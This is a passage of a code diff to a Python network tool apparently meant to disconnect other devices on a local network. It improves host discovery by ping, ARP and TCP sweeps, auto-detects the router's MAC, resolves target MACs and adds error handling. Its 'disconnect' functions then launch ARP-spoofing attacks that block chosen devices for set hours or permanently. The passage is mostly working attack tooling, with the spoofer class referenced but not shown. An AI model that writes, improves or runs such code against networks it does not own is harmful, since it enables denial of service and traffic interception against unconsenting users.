                 return None
-            with concurrent.futures.ThreadPoolExecutor(max_workers=120) as ex:
-                futs={ex.submit(ping,ip):ip for ip in hosts}; done=0
-                for f in concurrent.futures.as_completed(futs):
-                    done+=1
-                    if done%50==0: self.log(f"   Ping {done}/{total}","dim")
-                    res=f.result()
-                    if res:
-                        devs.append(res)
-                        mac=self._mac_cache(res['ip'])
-                        if mac: res['mac']=mac
+            with concurrent.futures.ThreadPoolExecutor(max_workers=150) as ex:
+                for res in ex.map(ping, hosts):
+                    if res: devs.append(res)
         except Exception as e: self.log(f"Ping: {e}","error")
         return devs
 
@@ -1636,32 +1938,33 @@ class NetworkScanner:
         devs=[]
         try:
             pkt=Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=network); found={}
-            for _ in range(3):
-                ans,_=srp(pkt,timeout=2,verbose=0,retry=1)
-                for _,r in ans:
+            iface = self.active_iface or conf.iface
+            for _ in range(2):
+                ans,_=srp(pkt,iface=iface,timeout=1.2,verbose=0,retry=1)
+                for s,r in ans:
                     if r.psrc not in found:
-                        found[r.psrc]={'ip':r.psrc,'mac':r.hwsrc.upper()}
-                        self.log(f"   ARP: {r.psrc}","success")
-                time.sleep(0.4)
+                        ms = max(1, int((r.time - s.sent_time) * 1000)) if hasattr(s, 'sent_time') and hasattr(r, 'time') else None
+                        found[r.psrc]={'ip':r.psrc,'mac':norm_mac(r.hwsrc),'ping_ms':ms}
+                        self.log(f"   ARP: {r.psrc} ({norm_mac(r.hwsrc)})","success")
+                time.sleep(0.15)
             devs=list(found.values())
         except PermissionError: self.log("   Need admin!","error")
         except Exception as e: self.log(f"   ARP: {e}","error")
         return devs
 
-    def _tcp_scan(self,network):
-        devs=[]; ports=[80,443,22,445,139,8080,21,23,3389,5900]
+    def _tcp_scan(self, hosts):
+        devs=[]; ports=[80,443,445,22,8080]
         try:
-            def chk(ip):
+            def chk(ip_s):
                 for p in ports:
                     try:
-                        s=socket.socket(); s.settimeout(0.3)
-                        if s.connect_ex((str(ip),p))==0: s.close(); return {'ip':str(ip),'mac':self._mac_cache(str(ip)) or '-'}
+                        s=socket.socket(); s.settimeout(0.15)
+                        if s.connect_ex((ip_s,p))==0: s.close(); return {'ip':ip_s,'mac':'-'}
                         s.close()
                     except: pass
                 return None
-            with concurrent.futures.ThreadPoolExecutor(max_workers=120) as ex:
-                for f in concurrent.futures.as_completed([ex.submit(chk,ip) for ip in ipaddress.IPv4Network(network,strict=False).hosts()]):
-                    r=f.result()
+            with concurrent.futures.ThreadPoolExecutor(max_workers=180) as ex:
+                for r in ex.map(chk, hosts):
                     if r: devs.append(r); self.log(f"   TCP: {r['ip']}","success")
         except Exception as e: self.log(f"TCP: {e}","error")
         return devs
@@ -1753,9 +2056,14 @@ class NetworkScanner:
     def _chk_prereq(self):
         if not SCAPY_AVAILABLE: messagebox.showerror("Error","pip install scapy"); return False
         if not is_admin(): messagebox.showerror("Error","Run as Administrator!"); return False
-        if not self.spoofer:
-            if not self.router_mac: messagebox.showerror("Error","Scan first to detect router MAC."); return False
-            self.spoofer=ARPSpoofer(self.router_ip,self.router_mac,self.my_mac)
+        if not self.router_ip:
+            self._detect_network()
+        if not self.router_mac and self.router_ip:
+            self.router_mac = self.get_mac(self.router_ip)
+        if not self.router_mac:
+            messagebox.showerror("Error", f"Could not detect router MAC for {self.router_ip or '?'}.\nEnsure you are connected to the network and run as Administrator.")
+            return False
+        self._sync_spoofer()
         return True
 
     def _valid_targets(self):
@@ -1763,12 +2071,27 @@ class NetworkScanner:
         if not sel: messagebox.showwarning("","Select device(s)!"); return []
         out=[]
         for item in sel:
-            v=self.tree.item(item)['values']; ip,mac=v[3],v[4]
+            v=list(self.tree.item(item)['values']); ip,mac=v[3],v[4]
             if ip==self.router_ip: self.log("⚠️ Cannot block router!","warning"); continue
             if ip==self.my_ip: self.log("⚠️ Cannot block yourself!","warning"); continue
-            if mac=="-": self.log(f"⚠️ Unknown MAC: {ip}","warning"); continue
-            out.append((item,ip,mac))
+            if not mac or mac=="-":
+                resolved = self.get_mac(ip)
+                if resolved:
+                    mac = resolved
+                    v[4] = mac
+                    self.tree.item(item, values=v)
+                    if ip in self.devices: self.devices[ip]['mac'] = mac
+                else:
+                    self.log(f"⚠️ Unknown MAC: {ip}","warning"); continue
+            out.append((item,ip,norm_mac(mac)))
         return out
+
+    def _on_spoof_error(self, ip, err):
+        def _ui():
+            self._set_status(ip, "🟢 ONLINE", "online")
+            self._update_stats()
+            self.log(f"❌ Disconnect failed for {ip}: {err}", "error")
+        self.root.after(0, _ui)
 
     def disconnect_selected(self):
         if not self._chk_prereq(): return
@@ -1780,20 +2103,20 @@ class NetworkScanner:
         if dlg.result_hours is None: return
         h=dlg.result_hours
         for item,ip,mac in tgts:
-            def _cb(ti,pk): self.root.after(0,lambda:self.log(f"   {ti}: {pk} pkts","dim"))
-            def _rcb(ti): self.root.after(0,lambda:self._reconnected(ti))
-            if self.spoofer.start_attack(ip,mac,_cb,hours=h,rcb=_rcb):
+            def _cb(ti,pk): self.log(f"   {ti}: {pk} pkts sent","dim")
+            def _rcb(ti): self.root.after(0,lambda t=ti:self._reconnected(t))
+            if self.spoofer.start_attack(ip,mac,_cb,hours=h,rcb=_rcb,err_cb=self._on_spoof_error):
                 self._set_status(ip,f"⛔ {h}h00m","blocked")
-                self.log(f"⛔ {ip} blocked for {h}h | Auto-reconnect in {h}h","error")
+                self.log(f"⛔ {ip} ({mac}) blocked for {h}h | Auto-reconnect in {h}h","error")
         self._update_stats()
 
     def disconnect_permanent(self):
         if not self._chk_prereq(): return
         for item,ip,mac in self._valid_targets():
-            def _cb(ti,pk): self.root.after(0,lambda:self.log(f"   {ti}: {pk} pkts","dim"))
-            if self.spoofer.start_attack(ip,mac,_cb):
+            def _cb(ti,pk): self.log(f"   {ti}: {pk} pkts sent","dim")
+            if self.spoofer.start_attack(ip,mac,_cb,err_cb=self._on_spoof_error):
                 self._set_status(ip,"⛔ BLOCKED","blocked")
-                self.log(f"⛔ {ip} permanently blocked","error")
+                self.log(f"⛔ {ip} ({mac}) permanently blocked","error")
         self._update_stats()
 
     def _reconnected(self,ip):
